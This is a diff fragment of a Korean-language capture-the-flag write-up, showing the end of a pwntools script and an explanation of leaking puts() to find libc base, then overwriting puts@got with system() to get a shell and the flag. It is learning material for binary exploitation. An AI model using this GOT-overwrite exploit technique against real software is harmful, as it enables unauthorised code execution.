@@ -42,9 +42,8 @@ p.sendafter(b'where: ', p64(e.got['puts']))
 p.sendafter(b'value: ', system_addr)
 p.interactive()
 ```
-따라서 추
-<empty-block/>
+따라서 출력되는 puts() 함수의 주소에 오프셋을 빼고 libc base 주소를 구한 후, system() 함수와 “/bin/sh” 문자열의 주소를 구한 다음 where 변수의 주소를 puts@got로 변경 후 system() 함수 주소를 입력하는 코드를 실행하면
 ![](27963aee20.png)
 플래그를 얻을 수 있다.
 # Notes
-read()로 정확한 바이트만 입력을 받을 시에는 sendline으로 보내면 개행이 밀려 다음 입력으로 들어가니 sendafter()나
+read()로 정확한 바이트만 입력을 받을 시에는 sendline으로 보내면 개행이 밀려 다음 입력으로 들어가니 sendafter()나 send()와 같이 개행이 없는 함수로 보내자.
